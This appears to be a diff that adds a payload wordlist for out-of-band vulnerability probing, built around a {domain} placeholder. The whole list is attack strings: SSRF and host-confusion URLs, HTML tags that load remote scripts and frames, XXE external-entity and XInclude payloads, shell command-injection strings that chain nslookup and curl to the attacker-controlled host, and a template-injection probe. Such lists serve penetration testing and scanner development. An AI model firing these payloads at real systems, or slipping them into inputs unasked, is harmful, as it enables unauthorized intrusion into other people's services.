@@ -1,0 +1,39 @@
+{domain}
+http://{domain}/
+https://{domain}/
+//{domain}/
+\\{domain}\x
+ftp://{domain}/
+http://{domain}:8080/
+http://user@{domain}/
+http://{domain}#@example.com/
+http://example.com@{domain}/
+http://{domain}/x?a=1
+foo@{domain}
+"foo"@{domain}
+foo+bar@{domain}
+foo@[{domain}]
+<img src="http://{domain}/">
+<script src="//{domain}/x.js"></script>
+<link rel=stylesheet href="//{domain}/x.css">
+<iframe src="//{domain}/"></iframe>
+<a href="//{domain}/">x</a>
+"><img src=//{domain}/>
+<!DOCTYPE a [<!ENTITY x SYSTEM "http://{domain}/">]><a>&x;</a>
+<!DOCTYPE a [<!ENTITY % x SYSTEM "http://{domain}/"> %x;]><a/>
+<a xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include href="http://{domain}/"/></a>
+|nslookup {domain}
+;nslookup {domain}
+&nslookup {domain}
+`nslookup {domain}`
+$(nslookup {domain})
+|| nslookup {domain}
+&& nslookup {domain}
+|curl http://{domain}/
+;curl http://{domain}/
+$(curl http://{domain}/)
+`curl http://{domain}/`
+{{7*7}}.{domain}
+a.{domain}
+www.{domain}
+Host: {domain}
